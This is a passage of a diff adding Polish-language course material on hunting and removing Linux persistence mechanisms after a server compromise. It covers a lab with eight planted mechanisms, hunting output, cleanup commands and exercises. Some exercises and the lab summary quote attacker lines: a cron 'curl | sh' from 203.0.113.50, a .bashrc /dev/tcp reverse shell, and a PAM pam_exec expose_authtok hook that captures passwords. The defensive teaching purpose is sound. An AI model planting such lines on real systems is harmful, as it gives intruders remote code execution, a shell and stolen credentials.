@@ -1,5 +1,1430 @@
 {
-  "theory": [],
-  "exercises": [],
-  "quiz": []
+  "theory": [
+    {
+      "type": "INTRO",
+      "heading": "Trwałość w Linuksie: gdzie atakujący zostawia klucz pod wycieraczką",
+      "body": "Po przejęciu serwera (np. przez RCE w aplikacji Java, 19/03–19/04) atakujący chce wrócić po restarcie, zmianie hasła czy łatce. Linux ma dziesiątki miejsc, w których program uruchamia się „sam”: harmonogramy (cron, timery systemd), usługi, pliki startowe powłoki, klucze SSH, biblioteki ładowane do każdego procesu, moduły PAM wywoływane przy logowaniu, skrypty MOTD, haki menedżera pakietów, udev, moduły jądra. W labie serwer dostaje 8 takich mechanizmów (z nieszkodliwymi ładunkami), część z podrobionymi datami. Wyzwolenie pokazuje ich działanie, polowanie z bazą znajduje 8/8 bez fałszywych alarmów, bez bazy — też 8/8, ale z 14 pozycjami do ręcznego przejrzenia; po usunięciu ponowne polowanie i wyzwalacze potwierdzają czystość.",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "Katalog miejsc trwałości (MITRE ATT&CK)",
+      "body": "Harmonogram: /etc/crontab, /etc/cron.d, /etc/cron.{hourly,daily,…}, /var/spool/cron/crontabs (crontab -e), at — T1053.003. systemd: jednostki i timery w /etc/systemd/system, /usr/lib/systemd/system, ~/.config/systemd/user, dowiązania w *.wants — T1543.002 / T1053.006. Konta i dostęp: ~/.ssh/authorized_keys (także z opcją command=), nowe konta, sudoers — T1098.004, T1136, T1548.003. Powłoka: /etc/profile, /etc/profile.d, /etc/bash.bashrc, ~/.bashrc, ~/.profile — T1546.004. Ładowanie bibliotek: /etc/ld.so.preload, LD_PRELOAD, /etc/ld.so.conf.d — T1574.006. Uwierzytelnienie: /etc/pam.d, moduły pam_*.so — T1556.003. Inicjalizacja: rc.local, init.d, MOTD (/etc/update-motd.d), udev rules (RUN+=) — T1037, T1546. Menedżer pakietów: haki APT/dpkg (APT::Update::Pre-Invoke), haki yum/dnf — T1546.016. Jądro: moduły (/etc/modules-load.d), rootkity eBPF — T1547.006. Aplikacja: webshell, podmieniony JAR, zadanie w schedulerze aplikacji.",
+      "code": null
+    },
+    {
+      "type": "ANALOGY",
+      "heading": "Zapasowe klucze w całym budynku",
+      "body": "Włamywacz, który raz wszedł, chowa klucze wszędzie: pod wycieraczką (klucz SSH), w skrzynce z bezpiecznikami (usługa systemd), w grafiku sprzątania (cron), w domofonie, który przy każdym dzwonku otwiera mu drzwi (PAM z kopią hasła), w tablicy ogłoszeń w windzie, którą każdy czyta po wejściu (MOTD), a nawet w automacie z kawą, którego używa każdy pracownik (ld.so.preload — każdy proces). Do tego przestawia daty na naklejkach, żeby klucze wyglądały na stare (timestomping). Ochrona nie musi pamiętać każdej kryjówki — wystarczy zdjęcie budynku sprzed włamania (baza) i porównanie.",
+      "code": null
+    },
+    {
+      "type": "VISUAL_EXAMPLE",
+      "heading": "Lab: 8 mechanizmów, wyzwolenie i polowanie",
+      "body": "Wyzwolenie (logowanie deploy, run-parts MOTD, apt-get update, uruchomienie usługi, PAM) zapisało w /tmp/hit.log: 1 apt, 1 bashrc, 82 ld.so.preload, 1 motd, 1 pam deploy, 1 systemd. Biblioteka z /etc/ld.so.preload załadowała się 82 razy — do każdego procesu dynamicznego (ldd /bin/true pokazuje ją jako pierwszą).\n\nPolowanie z bazą (snapshot sprzed incydentu):\nNOWY      T1053.003  /etc/cron.d/apt-compat-check  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.timer  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.service  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/timers.target.wants/dbus-org.freedesktop.update.timer\nNOWY      T1098.004  /root/.ssh/authorized_keys\nZMIENIONY T1546.004  /home/deploy/.bashrc\nNOWY      T1574.006  /etc/ld.so.preload\nZMIENIONY T1556.003  /etc/pam.d/common-auth\nNOWY      T1037      /etc/update-motd.d/99-sysinfo\nNOWY      T1546.016  /etc/apt/apt.conf.d/99periodic-check  [timestomp]\nNOWY      T1564.001  /usr/local/sbin/.pwlog\nNOWY      T1564.001  /usr/local/sbin/.upd\n\nPliki z [timestomp]: mtime cofnięty przez touch -d, ale ctime (ustawiany przez jądro) zdradza czas zmiany — np. cron: mtime=2025-03-14 03:12:00.000000000 +0000 ctime=2026-12-05 09:45:33.467218879 +0000.",
+      "code": null,
+      "image": "netsec/ns19-05-1.svg",
+      "imageAlt": "Lab: 8 mechanizmów trwałości. Harmonogram i usługi: cron (curl | sh): systemd .service+.timer: hak APT, MOTD. Dostęp i logowanie: klucz SSH roota: .bashrc z /dev/tcp: PAM expose_authtok. Każdy proces: /etc/ld.so.preload: 82 załadowań: usuwać najpierw. Część plików z podrobionym mtime — ctime zdradza czas zmiany."
+    },
+    {
+      "type": "CODE_BASIC",
+      "heading": "Ręczny przegląd trwałości",
+      "body": "Polecenia do pierwszego przeglądu podejrzanego serwera (najlepiej z zaufanych binarek, np. z nośnika — ld.so.preload może podmienić zachowanie poleceń).",
+      "code": "cat /etc/ld.so.preload 2>/dev/null; ldd /bin/ls          # biblioteka przed libc = alarm\nls -la /etc/cron.* /var/spool/cron/crontabs; cat /etc/crontab\nsystemctl list-timers --all; systemctl list-unit-files --state=enabled\nfind /etc/systemd /usr/lib/systemd ~/.config/systemd -newer /etc/hostname -type f\nfor u in /root /home/*; do cat $u/.ssh/authorized_keys 2>/dev/null; done\ngrep -rn 'pam_exec\\|pam_script' /etc/pam.d/\nls -la /etc/update-motd.d /etc/apt/apt.conf.d /etc/udev/rules.d /etc/modules-load.d\ndpkg --verify                       # zmienione pliki pakietów (5 = suma MD5)\ndpkg -S /etc/cron.d/apt-compat-check  # brak właściciela = dodany ręcznie\nstat -c '%n mtime=%y ctime=%z' /etc/cron.d/*   # timestomping: mtime << ctime\nfind / -xdev -name '.*' -path '*/bin/*' -o -name '.*' -path '/usr/local/*' 2>/dev/null"
+    },
+    {
+      "type": "CODE_PRACTICAL",
+      "heading": "Lab: polowanie z bazą i bez bazy",
+      "body": "hunt.py przegląda 54 plików w miejscach trwałości. Z bazą: NOWY/ZMIENIONY względem snapshotu. Bez bazy: plik spoza pakietów (dpkg -S) lub zmieniony plik pakietu (dpkg --verify) i wskaźniki w treści (curl|sh, /dev/tcp, nohup, pam_exec expose_authtok, ukryte pliki, IP, haki APT) albo kategoria wysokiego ryzyka.",
+      "code": "python3 hunt.py snapshot /root/base.json        # przed incydentem (FIM)\npython3 hunt.py hunt /root/base.json inventory.json\n\nz bazą:  znalezione 8/8 + 4 powiązane artefakty (/etc/systemd/system/dbus-org.freedesktop.update.timer, /etc/systemd/system/timers.target.wants/dbus-org.freedesktop.update.timer, /usr/local/sbin/.pwlog, /usr/local/sbin/.upd), fałszywe alarmy: 0\nbez bazy: znalezione 8/8, do ręcznego przejrzenia także 14 fałszywych alarmów:\n  /etc/apt/apt.conf.d/docker-autoremove-suggests, /etc/apt/apt.conf.d/docker-clean, /etc/apt/apt.conf.d/docker-gzip-indexes, /etc/apt/apt.conf.d/docker-no-languages, /etc/profile, /etc/systemd/system/multi-user.target.wants/e2scrub_reap.service, /etc/systemd/system/timers.target.wants/apt-daily-upgrade.timer, /etc/systemd/system/timers.target.wants/apt-daily.timer …\n\npo usunięciu: z bazą 0 znalezisk, wyzwalacze: brak",
+      "image": "netsec/ns19-05-2.svg",
+      "imageAlt": "Polowanie: z bazą i bez. Z bazą (FIM): 8/8 mechanizmów: +4 artefakty: 0 fałszywych alarmów. Bez bazy: 8/8 mechanizmów: dpkg -S / --verify: +14 fałszywych. Inwentarz: backup-db, app.service: klucz CI: legalne zmiany pominięte. Baza zamienia polowanie w porównanie."
+    },
+    {
+      "type": "STEP_BY_STEP",
+      "heading": "Bezpieczne usuwanie trwałości",
+      "body": "1. Zabezpiecz dowody PRZED zmianami: kopia plików (z metadanymi: stat, sha256), lista procesów i połączeń, ewentualnie obraz dysku i pamięci (rozdział o DFIR).\n2. Ustal zakres: polowanie we wszystkich kategoriach, nie tylko w tej, którą znalazł alert — atakujący zostawia kilka mechanizmów (w labie 8).\n3. Najpierw /etc/ld.so.preload i biblioteka: dopóki istnieje, każde polecenie (także Twoje narzędzia) ładuje obcy kod.\n4. Usuń mechanizm I jego ładunek (jednostka + timer + dowiązanie w *.wants; wpis PAM + skrypt; hak APT + plik .upd).\n5. Przywróć zmienione pliki pakietów z czystego źródła (apt-get install --reinstall, kopia z bazy), nie edytuj „na oko”.\n6. Zablokuj drogę powrotu: rotacja kluczy SSH i haseł (PAM mógł je przechwycić!), łatka wektora wejścia.\n7. Weryfikacja: ponowne polowanie (0 znalezisk) i wyzwalacze (brak śladów) — jak w labie.\n8. Gdy zaufanie do systemu jest utracone (rootkit, zmienione binarki, brak bazy) — odbuduj serwer z obrazu i przenieś dane, zamiast czyścić.",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "Baza, FIM i timestomping",
+      "body": "Baza (baseline) to stan referencyjny: hashe i metadane plików w miejscach trwałości (i nie tylko), zebrane na czystym systemie — narzędzia FIM (AIDE, Wazuh syscheck, osquery — 19/06) robią to automatycznie i alarmują przy zmianie. Bez bazy obrońca opiera się na menedżerze pakietów: dpkg -S/rpm -qf (czy plik należy do pakietu), dpkg --verify/rpm -Va (czy plik pakietu został zmieniony) oraz na wskaźnikach w treści — skuteczne, ale głośne (w labie 14 fałszywych alarmów: pliki z obrazu Dockera, dowiązania tworzone przez skrypty pakietów, /etc/profile i .bashrc kopiowane przy instalacji). Timestomping to podrabianie czasu modyfikacji (touch -d, utimensat) — mtime i atime da się ustawić, ctime (zmiana i-węzła) ustawia jądro przy każdej zmianie i nie da się go cofnąć bez zmiany zegara systemu lub edycji surowego systemu plików. mtime dużo starszy niż ctime w pliku konfiguracyjnym to silny sygnał (w labie: /etc/cron.d/apt-compat-check, /etc/systemd/system/dbus-org.freedesktop.update.timer, /etc/systemd/system/dbus-org.freedesktop.update.service, /etc/apt/apt.conf.d/99periodic-check).",
+      "code": null,
+      "image": "netsec/ns19-05-3.svg",
+      "imageAlt": "mtime vs ctime. Atakujący: touch -d 2025-03-14: mtime podrobiony: plik „wygląda na stary”. Jądro: ctime = czas zmiany: nie do cofnięcia touch: oś czasu po ctime. Wniosek: ctime − mtime > 1 dzień: w pliku konfiguracji: silny sygnał. Timestomping oszukuje ls -l, nie oszukuje stat."
+    },
+    {
+      "type": "USAGE",
+      "heading": "Wykrywanie ciągłe zamiast polowania po fakcie",
+      "body": "auditd (19/03): watch -p wa na /etc/cron*, /etc/systemd/system, /etc/ld.so.preload, /etc/pam.d, /etc/update-motd.d, /etc/apt/apt.conf.d, authorized_keys. FIM (19/06): AIDE/Wazuh/osquery na tych samych ścieżkach + alert przy zmianie. eBPF (19/04): Falco ma reguły na zapis do katalogów cron, systemd, modyfikację authorized_keys, ld.so.preload. osquery: tabele crontab, systemd_units, authorized_keys, shell_history, ld_preload, process_envs (LD_PRELOAD w środowisku procesów). Inwentarz zmian (CMDB, Ansible, GitOps): każda legalna zmiana w miejscu trwałości ma właściciela i ticket — w labie inventory.json z 3 pozycjami (backup-db, app.service, klucz CI) pozwala odróżnić je od trwałości atakującego. Najlepiej: niezmienna infrastruktura — serwery z obrazu, zmiany tylko przez potok; ręczna zmiana sama jest alertem.",
+      "code": null
+    },
+    {
+      "type": "PITFALL",
+      "heading": "Pułapki polowania i sprzątania",
+      "body": "Zatrzymanie się na pierwszym znalezisku — w labie 8 mechanizmów i 4 powiązane artefakty. Ufanie poleceniom na zainfekowanym hoście — biblioteka w ld.so.preload (lub rootkit) może ukrywać pliki i procesy przed ls, ps, netstat; używaj statycznych binarek z nośnika, analizy offline obrazu dysku albo osquery/EDR. Ufanie mtime — timestomping (w labie mtime 2025, ctime dzisiejszy). Usunięcie wpisu PAM bez rotacji haseł — pam_exec z expose_authtok mógł zebrać hasła wszystkich logujących się. Usunięcie usługi bez timera i dowiązania w *.wants. Edycja zmienionych plików pakietów ręcznie zamiast przywrócenia z pakietu. Usuwanie przed zabezpieczeniem dowodów. Pomijanie miejsc „nietypowych”: haki APT, udev, MOTD, git hooks w repozytoriach na serwerze, systemd user units, zadania w schedulerze aplikacji. Polowanie bez bazy — dużo szumu (14 pozycji w labie).",
+      "code": null,
+      "image": "netsec/ns19-05-4.svg",
+      "imageAlt": "Usuwanie trwałości. Przed: dowody (stat, hash): pełne polowanie: zaufane narzędzia. Usuwanie: preload najpierw: mechanizm + ładunek: przywróć z pakietu. Po: rotacja haseł i kluczy: ponowne polowanie: 0: wyzwalacze: brak. Przy utracie zaufania — odbuduj serwer z obrazu."
+    },
+    {
+      "type": "NOTE",
+      "heading": "Trwałość w świecie aplikacji Java",
+      "body": "Na serwerze aplikacji Java dochodzą miejsca specyficzne: webshell (plik .jsp w katalogu aplikacji Tomcata — T1505.003), podmieniony lub dodatkowy JAR w katalogu bibliotek albo w lib/ serwera aplikacyjnego (ładowany przy starcie), agent JVM dopisany do JAVA_TOOL_OPTIONS lub jednostki systemd (-javaagent:/tmp/.a.jar — ładuje kod do każdej JVM), zmieniony skrypt startowy (setenv.sh, application.yml z nowym endpointem), zadania w schedulerze aplikacji (Quartz w bazie danych!), dodatkowe konto administratora w samej aplikacji. Wykrywanie: FIM na katalogu aplikacji i JDK (19/06), kontrola sum kontrolnych JAR względem artefaktu z repozytorium (Nexus/Artifactory, podpisy — 17/09), osquery process_envs dla JAVA_TOOL_OPTIONS, audyt konfiguracji w Git. Najlepsza obrona: obraz kontenera tylko do odczytu i wdrożenia tylko przez potok — trwałość w systemie plików kontenera znika przy restarcie.",
+      "code": null
+    },
+    {
+      "type": "CODE_WRONG",
+      "heading": "Sprzątanie, które zostawia furtkę",
+      "body": "Typowe błędy po znalezieniu jednego mechanizmu.",
+      "code": "# 1) usunięty cron, reszta zostaje — lab: 8 mechanizmów\nrm /etc/cron.d/apt-compat-check\n\n# 2) usługa bez timera i dowiązania\nrm /etc/systemd/system/dbus-org.freedesktop.update.service\n# zostaje: .timer i timers.target.wants/...timer\n\n# 3) wpis PAM usunięty, hasła nie zmienione — pam_exec expose_authtok już je zebrał\nsed -i '/pam_exec/d' /etc/pam.d/common-auth\n\n# 4) narzędzia z zainfekowanego hosta, gdy działa ld.so.preload — każde polecenie ładuje obcą bibliotekę\nls -la /etc/; ps aux   # lab: 82 załadowań w trakcie scenariusza\n\n# 5) ufanie mtime\nls -l /etc/cron.d/     # pokazuje 2025-03-14 — podrobione (ctime dzisiejszy)"
+    },
+    {
+      "type": "CODE_RIGHT",
+      "heading": "Usunięcie i weryfikacja z labu",
+      "body": "Kolejność: preload → mechanizmy z ładunkami → przywrócenie plików pakietów → weryfikacja.",
+      "code": "rm -f /etc/ld.so.preload /usr/lib/x86_64-linux-gnu/libsystemd-helper.so.0   # najpierw!\nrm -f /etc/cron.d/apt-compat-check\nrm -f /etc/systemd/system/timers.target.wants/dbus-org.freedesktop.update.timer \\\n      /etc/systemd/system/dbus-org.freedesktop.update.*\nsed -i '/backup@prod-db01/d' /root/.ssh/authorized_keys\nsed -i '/\\/dev\\/tcp\\/203.0.113.50/d' /home/deploy/.bashrc\ncp /root/common-auth.orig /etc/pam.d/common-auth     # z bazy / pakietu, nie „na oko”\nrm -f /usr/local/sbin/.pwlog /usr/local/sbin/.upd /etc/update-motd.d/99-sysinfo \\\n      /etc/apt/apt.conf.d/99periodic-check\n# + rotacja haseł i kluczy, łatka wektora wejścia\n\n# weryfikacja: polowanie → 0 znalezisk, wyzwalacze → brak"
+    },
+    {
+      "type": "SUMMARY",
+      "heading": "Najważniejsze fakty",
+      "body": "Miejsca trwałości: cron i timery, usługi systemd, authorized_keys, pliki startowe powłoki, /etc/ld.so.preload, PAM (pam_exec expose_authtok), MOTD, haki APT, rc.local/init.d, udev, moduły jądra, sudoers, konta; w Javie: webshell, JAR, -javaagent/JAVA_TOOL_OPTIONS, scheduler aplikacji. Lab: 8 mechanizmów; ld.so.preload załadowane 82 razy; z bazą 8/8 + 4 artefakty, 0 fałszywych alarmów; bez bazy 8/8 i 14 fałszywych alarmów (dpkg -S, dpkg --verify, wskaźniki). Timestomping: mtime da się podrobić, ctime nie. Sprzątanie: dowody → wszystkie mechanizmy z ładunkami (preload najpierw) → przywrócenie z pakietu → rotacja haseł/kluczy → weryfikacja; przy utracie zaufania — odbudowa z obrazu. Egzaminy: CySA+ (IR, analiza hosta), Security+ (wskaźniki), BTL1.",
+      "code": null
+    }
+  ],
+  "exercises": [
+    {
+      "prompt": "Nowy plik w /etc/cron.d z curl | sh — przygotuj analizę i test poprawki.\napt-compat-check: */10 … curl -s http://203.0.113.50/u | sh; mtime 2025, ctime dziś.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: cron.",
+      "solution": "Wniosek: Trwałość przez cron z timestompingiem.\nSprawdzenie: dpkg -S (brak właściciela), stat (ctime).\nOdbiór: Usunięcie, blokada adresu, reguła auditd na /etc/cron.d.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Usługa dbus-org…update z timerem — przygotuj analizę i test poprawki.\nJednostka i timer w /etc/systemd/system + dowiązanie w timers.target.wants.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: systemd.",
+      "solution": "Wniosek: Trwałość przez systemd udającą komponent systemu.\nSprawdzenie: systemctl list-timers, dpkg -S.\nOdbiór: Usunięcie jednostki, timera i dowiązania.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Klucz SSH „backup@prod-db01” u roota — przygotuj analizę i test poprawki.\nNowa linia w /root/.ssh/authorized_keys.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: ssh_keys.",
+      "solution": "Wniosek: Trwałość przez klucz SSH.\nSprawdzenie: Fingerprint, logowania tym kluczem (auth.log).\nOdbiór: Usunięcie, PermitRootLogin no, inwentarz kluczy.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": ".bashrc z /dev/tcp — przygotuj analizę i test poprawki.\nLinia z nohup i /dev/tcp/203.0.113.50/443 w ~deploy/.bashrc.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: shell_init.",
+      "solution": "Wniosek: Powłoka zwrotna przy każdym logowaniu.\nSprawdzenie: Porównanie z bazą, historia logowań deploy.\nOdbiór: Usunięcie linii, rotacja hasła deploy.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "ldd pokazuje obcą bibliotekę przed libc — przygotuj analizę i test poprawki.\n/usr/lib/…/libsystemd-helper.so.0 w każdym procesie.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: 82 załadowań.",
+      "solution": "Wniosek: Trwałość przez /etc/ld.so.preload.\nSprawdzenie: cat /etc/ld.so.preload, dpkg -S biblioteki.\nOdbiór: Usunąć NAJPIERW, użyć zaufanych binarek.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "pam_exec z expose_authtok w common-auth — przygotuj analizę i test poprawki.\nPierwsza linia: auth optional pam_exec.so quiet expose_authtok /usr/local/sbin/.pwlog.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: pam.",
+      "solution": "Wniosek: Przechwytywanie haseł przy logowaniu.\nSprawdzenie: dpkg --verify / porównanie z bazą, skrypt .pwlog.\nOdbiór: Przywrócić plik, zmienić WSZYSTKIE hasła.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Nowy skrypt w /etc/update-motd.d — przygotuj analizę i test poprawki.\n99-sysinfo wykonywany przy każdym logowaniu SSH.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: motd.",
+      "solution": "Wniosek: Trwałość przez MOTD.\nSprawdzenie: Treść skryptu, właściciel pakietu.\nOdbiór: Usunięcie, FIM na katalogu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "APT::Update::Pre-Invoke w apt.conf.d — przygotuj analizę i test poprawki.\n99periodic-check uruchamia /usr/local/sbin/.upd.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: apt_hooks.",
+      "solution": "Wniosek: Trwałość przez hak menedżera pakietów.\nSprawdzenie: Lista apt.conf.d, dpkg -S.\nOdbiór: Usunięcie haka i skryptu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Ukryte pliki w /usr/local/sbin — przygotuj analizę i test poprawki.\n.pwlog i .upd — nazwy zaczynające się od kropki.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: hidden_bins.",
+      "solution": "Wniosek: Ładunki mechanizmów trwałości.\nSprawdzenie: Skąd wywoływane (grep po konfiguracji).\nOdbiór: Usunąć razem z mechanizmem.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "mtime 2025, ctime dzisiejszy — przygotuj analizę i test poprawki.\nPlik konfiguracyjny „stary”, ale ctime świeży.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: timestomp.",
+      "solution": "Wniosek: Timestomping.\nSprawdzenie: stat, oś czasu ctime.\nOdbiór: Oś czasu po ctime, nie mtime.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Polowanie bez bazy daje kilkanaście pozycji — przygotuj analizę i test poprawki.\nPliki z obrazu, dowiązania systemd, /etc/profile.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: 14 FP.",
+      "solution": "Wniosek: Fałszywe alarmy metody bez bazy.\nSprawdzenie: dpkg -S, kontekst pliku.\nOdbiór: Baza/FIM, inwentarz zmian.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Legalny cron backup-db — przygotuj analizę i test poprawki.\nPlik spoza pakietów w /etc/cron.d.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: inventory.",
+      "solution": "Wniosek: Udokumentowana zmiana administratora.\nSprawdzenie: Inwentarz (ticket CHG).\nOdbiór: Wpis w inwentarzu, brak alertu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Usunięto usługę, wraca po restarcie — przygotuj analizę i test poprawki.\nPo reboot znów działa.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Pułapki.",
+      "solution": "Wniosek: Zostawiony timer lub inny mechanizm.\nSprawdzenie: list-timers, pełne polowanie.\nOdbiór: Usunąć wszystkie elementy, weryfikacja.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "ls nie pokazuje pliku, który widać w obrazie dysku — przygotuj analizę i test poprawki.\nRóżnica między hostem a analizą offline.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Rootkit.",
+      "solution": "Wniosek: Rootkit/biblioteka preload ukrywa pliki.\nSprawdzenie: Analiza offline, statyczne narzędzia.\nOdbiór: Odbudowa serwera z obrazu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "JAVA_TOOL_OPTIONS z -javaagent w jednostce — przygotuj analizę i test poprawki.\nAgent ładowany do każdej JVM z /tmp/.a.jar.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Java.",
+      "solution": "Wniosek: Trwałość w JVM przez agenta.\nSprawdzenie: osquery process_envs, jednostka systemd.\nOdbiór: Usunięcie, FIM na jednostkach.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Nowy .jsp w katalogu aplikacji Tomcata — przygotuj analizę i test poprawki.\nPlik spoza artefaktu wdrożenia.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Java.",
+      "solution": "Wniosek: Webshell.\nSprawdzenie: Porównanie z artefaktem, logi dostępu.\nOdbiór: Usunięcie, wdrożenie z potoku, FIM.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Zadanie Quartz w bazie aplikacji — przygotuj analizę i test poprawki.\nNowe zadanie uruchamia polecenie co godzinę.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Java.",
+      "solution": "Wniosek: Trwałość w schedulerze aplikacji.\nSprawdzenie: Tabele QRTZ_*, audyt aplikacji.\nOdbiór: Usunięcie, kontrola dostępu do panelu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Reguła udev z RUN+= — przygotuj analizę i test poprawki.\nSkrypt uruchamiany przy podłączeniu urządzenia.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. udev.",
+      "solution": "Wniosek: Trwałość przez udev.\nSprawdzenie: /etc/udev/rules.d, dpkg -S.\nOdbiór: Usunięcie, FIM.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Moduł w /etc/modules-load.d — przygotuj analizę i test poprawki.\nNieznany moduł jądra ładowany przy starcie.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Jądro.",
+      "solution": "Wniosek: Trwałość/rootkit w jądrze.\nSprawdzenie: lsmod, modinfo, podpis modułu.\nOdbiór: Odbudowa, Secure Boot z podpisami modułów.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Po sprzątaniu atakujący loguje się hasłem deploy — przygotuj analizę i test poprawki.\nHasło nie zmienione po incydencie.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Pułapki.",
+      "solution": "Wniosek: Hasła przechwycone (PAM) lub znane.\nSprawdzenie: Rotacja nie wykonana.\nOdbiór: Rotacja haseł i kluczy po każdym incydencie.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Wynik polowania z bazą:\nNOWY      T1053.003  /etc/cron.d/apt-compat-check  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.timer  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.service  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/timers.target.wants/dbus-org.freedesktop.update.timer\nNOWY      T1098.004  /root/.ssh/authorized_keys\nZMIENIONY T1546.004  /home/deploy/.bashrc\nNOWY      T1574.006  /etc/ld.so.preload\nZMIENIONY T1556.003  /etc/pam.d/common-auth\nNOWY      T1037      /etc/update-motd.d/99-sysinfo\nNOWY      T1546.016  /etc/apt/apt.conf.d/99periodic-check  [timestomp]\nNOWY      T1564.001  /usr/local/sbin/.pwlog\nNOWY      T1564.001  /usr/local/sbin/.upd\nPogrupuj znaleziska w mechanizmy (mechanizm + jego ładunki/elementy) i ułóż plan usunięcia w odpowiedniej kolejności.",
+      "hint": "Preload pierwszy; usługa = jednostka + timer + dowiązanie.",
+      "solution": "Mechanizmy: 1) ld.so.preload + biblioteka libsystemd-helper.so.0 — usunąć NAJPIERW; 2) cron apt-compat-check; 3) systemd: .service + .timer + dowiązanie w timers.target.wants; 4) klucz SSH roota; 5) .bashrc deploy; 6) PAM common-auth + /usr/local/sbin/.pwlog; 7) MOTD 99-sysinfo; 8) hak APT 99periodic-check + /usr/local/sbin/.upd. Kolejność: dowody → preload → pozostałe mechanizmy z ładunkami → przywrócenie common-auth z bazy/pakietu → rotacja haseł (PAM) i kluczy → weryfikacja (lab: 0 znalezisk, wyzwalacze: brak)."
+    },
+    {
+      "prompt": "Plik /etc/cron.d/apt-compat-check: mtime=2025-03-14 03:12:00.000000000 +0000 ctime=2026-12-05 09:45:33.467218879 +0000. Wyjaśnij, co oznacza ta para czasów, i zaplanuj oś czasu incydentu.",
+      "hint": "mtime vs ctime.",
+      "solution": "mtime (2025-03-14) został ustawiony przez touch -d — timestomping, by plik wyglądał na stary. ctime ustawia jądro przy każdej zmianie metadanych/treści i nie da się go cofnąć zwykłymi narzędziami — pokazuje rzeczywisty czas utworzenia/zmiany pliku. Oś czasu buduj po ctime wszystkich znalezisk (w labie wszystkie mechanizmy mają ctime w kilkusekundowym oknie — jedna sesja atakującego), skoreluj z logami (auth.log, auditd — kto był zalogowany) i z czasem RCE."
+    },
+    {
+      "prompt": "Porównaj polowanie z bazą i bez bazy w labie: z bazą 8/8 + 4 artefakty i 0 FP; bez bazy 8/8 i 14 FP (/etc/apt/apt.conf.d/docker-autoremove-suggests, /etc/apt/apt.conf.d/docker-clean, /etc/apt/apt.conf.d/docker-gzip-indexes, /etc/apt/apt.conf.d/docker-no-languages, /etc/profile, /etc/systemd/system/multi-user.target.wants/e2scrub_reap.service, /etc/systemd/system/timers.target.wants/apt-daily-upgrade.timer, /etc/systemd/system/timers.target.wants/apt-daily.timer …). Skąd biorą się fałszywe alarmy i jak je ograniczyć?",
+      "hint": "Pliki spoza pakietów z obrazu i skryptów pakietów.",
